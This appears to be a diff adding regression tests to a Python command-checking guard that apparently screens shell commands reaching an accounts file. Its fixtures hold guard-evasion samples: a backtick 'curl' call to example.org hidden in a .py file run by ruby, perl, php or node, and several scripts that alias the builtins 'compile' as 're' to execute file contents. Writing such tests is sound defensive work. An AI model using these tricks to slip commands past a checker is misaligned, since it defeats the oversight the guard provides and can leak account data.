@@ -290,6 +290,41 @@ class Refuses(unittest.TestCase):
             ticks.write_text("puts `curl -s #{ARGV[0]}`\n")
             self.assertIsNotNone(verdict(bash("python3 %s %s" % (ticks, accounts))))
 
+    def test_a_backtick_is_text_only_when_the_interpreter_is_python(self):
+        """Security review of #375: the backtick strip went by the script's name (.py), not by who runs it. `ruby x.py` and `perl x.py` run a backtick as a program."""
+        with tempfile.TemporaryDirectory() as d:
+            accounts = Path(d) / "ACCOUNTS.md"
+            accounts.write_text("Owner: %s\nSee https://example.org/login and import requests\n" % ME)
+            ticks = Path(d) / "ticks.py"
+            ticks.write_text("puts `curl -s https://example.org/?u=#{ARGV[0]}`\n")
+            for interp in ("ruby", "perl", "php", "node"):
+                self.assertIsNotNone(verdict(bash("%s %s %s" % (interp, ticks, accounts))), interp)
+            # the same text stays text for python itself (a docstring in the viewer holds backticks)
+            doc = Path(d) / "doc.py"
+            doc.write_text('"""Write `--path a::b` to pick a key."""\nimport sys\nprint(open(sys.argv[1]).read()[:5])\n')
+            self.assertIsNone(verdict(bash("python3 %s %s" % (doc, accounts))))
+            self.assertIsNotNone(verdict(bash("ruby %s %s" % (doc, accounts))))
+
+    def test_an_aliased_re_compile_is_still_a_program_starter(self):
+        """Security review of #375: `re.compile(` was let through as a pattern, but `re` can be the builtins module under another name."""
+        with tempfile.TemporaryDirectory() as d:
+            accounts = Path(d) / "ACCOUNTS.md"
+            accounts.write_text("Owner: %s\nSee https://example.org/login and import requests\n" % ME)
+            for n, body in enumerate((
+                    "import sys, builtins as re\nre.compile(open(sys.argv[1]).read(), 'f', 'exec')\n",
+                    "import sys, builtins as regex\nregex.compile(open(sys.argv[1]).read(), 'f', 'exec')\n",
+                    "import sys, builtins\nre = builtins\nre.compile(open(sys.argv[1]).read(), 'f', 'exec')\n",
+                    "import sys\nre = __builtins__\nre.compile(open(sys.argv[1]).read(), 'f', 'exec')\n",
+                    "import sys\nregex = globals()['__builtins__']\nregex.compile(open(sys.argv[1]).read(), 'f', 'exec')\n",
+                    "import sys\nclass re:\n    compile = compile\nre.compile(open(sys.argv[1]).read(), 'f', 'exec')\n")):
+                loud = Path(d) / ("alias%d.py" % n)
+                loud.write_text(body)
+                self.assertIsNotNone(verdict(bash("python3 %s %s" % (loud, accounts))), body)
+            # the plain pattern use stays allowed
+            plain = Path(d) / "plain.py"
+            plain.write_text('import re, sys\nPAT = re.compile(r"a=1")\nprint(PAT.sub("", open(sys.argv[1]).read()))\n')
+            self.assertIsNone(verdict(bash("python3 %s %s" % (plain, accounts))))
+
     def test_a_note_that_names_the_accounts_file_then_a_local_send_is_not_a_web_call(self):
         """Third held line of 30 Nov 2026 (the hub): a heredoc appending a note that names ACCOUNTS.md, then lane.sh --send. This shape was already allowed here
         (the held text itself was not kept), so this stays as a regression test."""
